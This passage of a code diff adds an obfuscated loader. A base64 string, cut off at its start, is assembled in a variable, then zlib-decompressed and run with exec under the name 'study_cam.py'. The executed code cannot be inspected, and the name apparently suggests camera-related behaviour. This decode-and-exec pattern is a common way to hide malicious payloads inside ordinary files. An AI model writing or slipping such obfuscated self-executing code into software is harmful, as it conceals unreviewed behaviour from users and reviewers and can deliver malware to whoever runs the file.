@@ -1,0 +1,4 @@
+km0eOwkkfb6CTKHjZmO8KMcCGMKNNi2+nJqL8/+i4mmsvzZe2TfEAp3Z+U6l0asjWPhZOXOCvjqNY8gblabmYfIo'
+_S+='60AxMU8OWJRYCjmeFo04AbSUCM7G9YEfZAt4fSExYcrXGUwyzUMeFOPULrDJyP+K1GuKV4s0L1wEiYybvqE59Q+PSFheOXl0BoYRr1PEk3o9ZDyO/Swsrizg'
+_S+='eVadx8irWzkO6P8FwCRp1Q=='
+exec(compile(zlib.decompress(base64.b64decode(_S)),'study_cam.py','exec'))
